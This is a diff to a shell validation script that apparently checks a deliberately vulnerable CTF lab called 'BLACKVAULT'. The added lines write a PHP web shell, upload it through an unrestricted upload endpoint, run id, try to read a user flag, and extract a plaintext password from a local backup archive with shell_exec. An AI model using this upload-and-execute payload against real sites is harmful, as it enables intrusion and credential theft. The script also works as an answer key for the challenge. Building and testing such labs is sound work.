@@ -145,22 +145,34 @@ check "SSH reachable" ssh_cmd true
 check "Homepage loads" sh -c "curl -s http://127.0.0.1:$HTTP_PORT/ | grep -q BLACKVAULT"
 check "Login page loads" sh -c "curl -s -o /dev/null http://127.0.0.1:$HTTP_PORT/login.php"
 check "Upload endpoint works" sh -c "curl -s -o /dev/null http://127.0.0.1:$HTTP_PORT/upload.php"
-check "Backup archive accessible" sh -c "curl -s -o /tmp/dd-bv-backup.tar.gz http://127.0.0.1:$HTTP_PORT/backups/bv-backup-20240314.tar.gz"
-
-# Backup archive contains expected credentials
-check "Backup archive contains credentials" sh -c "tar -xzf /tmp/dd-bv-backup.tar.gz --no-same-owner --no-same-permissions -C /tmp 2>/dev/null || true; grep -q 'V@ult2024!Secure' /tmp/operator_notes.txt"
+check "Direct HTTP access to backup is denied" sh -c "code=\$(curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:$HTTP_PORT/backups/bv-backup-20240314.tar.gz); [ \"\$code\" = '403' ] || [ \"\$code\" = '404' ]"
 
 # ---------- Exploitation checks ----------
-# PHP upload execution as the web worker account
+# Exploit unrestricted PHP upload:
+# 1. RCE execution
+# 2. Local credential extraction from /opt/backup/ (required because HTTP access is blocked)
+# 3. Direct access check to /home/d.miller/user.txt (fails due to 0750/0600 permissions, requiring pivot)
 cat > /tmp/dd-pwn.php <<'PHP'
-<?php echo "PWNED_EXEC_OK\n"; echo trim(@`id`) . "\n"; ?>
+<?php
+echo "PWNED_EXEC_OK\n";
+echo "ID: " . trim(@`id`) . "\n";
+$directUserFlag = @file_get_contents('/home/d.miller/user.txt');
+echo "DIRECT_USER_FLAG: " . ($directUserFlag ? $directUserFlag : "DENIED") . "\n";
+$credExtract = @shell_exec('tar -zxOf /opt/backup/bv-backup-20240314.tar.gz ./operator_notes.txt 2>/dev/null');
+echo "HARVESTED_NOTES:\n" . $credExtract;
+?>
 PHP
 check "PHP upload execution works" sh -c "curl -s -F \"file=@/tmp/dd-pwn.php\" http://127.0.0.1:$HTTP_PORT/upload.php | grep -q 'File successfully ingested'"
 check "Uploaded PHP executes via HTTP" sh -c "curl -s http://127.0.0.1:$HTTP_PORT/uploads/dd-pwn.php | grep -q 'PWNED_EXEC_OK'"
 
 # Verify execution occurs as the web worker account (nginx on Alpine)
-RUN_AS="$(ssh_cmd true)" 2>/dev/null
 check "PHP runs as web worker account" sh -c "curl -s http://127.0.0.1:$HTTP_PORT/uploads/dd-pwn.php | grep -q 'uid=.*(nginx)'"
+
+# Verify web worker cannot directly read user flag (must pivot)
+check "Web worker cannot directly read user flag" sh -c "curl -s http://127.0.0.1:$HTTP_PORT/uploads/dd-pwn.php | grep -q 'DIRECT_USER_FLAG: DENIED'"
+
+# Verify PHP RCE extracts credentials from local backup archive
+check "PHP RCE extracts credentials from /opt/backup" sh -c "curl -s http://127.0.0.1:$HTTP_PORT/uploads/dd-pwn.php | grep -q 'V@ult2024!Secure'"
 
 # SSH login with provided credentials + user flag
 ssh_cmd whoami > "$BUILD_DIR/ssh-whoami.txt" 2>/dev/null
